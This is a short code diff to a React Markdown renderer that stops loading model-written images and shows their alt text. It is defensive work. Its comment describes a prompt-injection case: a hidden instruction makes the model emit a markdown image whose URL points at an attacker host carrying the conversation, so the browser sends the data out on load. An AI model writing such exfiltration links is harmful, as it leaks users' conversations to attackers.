@@ -181,14 +181,9 @@ export function Markdown({ content, components }: Props) {
                     </td>
                 ),
 
-                // Images
-                img: ({ src, alt }) => (
-                    <img
-                        src={src}
-                        alt={alt ?? ""}
-                        className="my-5 max-h-[600px] max-w-full rounded-xl border object-contain"
-                    />
-                ),
+                // Images written by the model are never loaded: a prompt injection hidden in a document could make
+                // it write ![](https://attacker/?d=<conversation>) and the browser would send the data at once.
+                img: ({ alt }) => <span>{alt}</span>,
 
                 ...components,
             }}>{content}</ReactMarkdown>
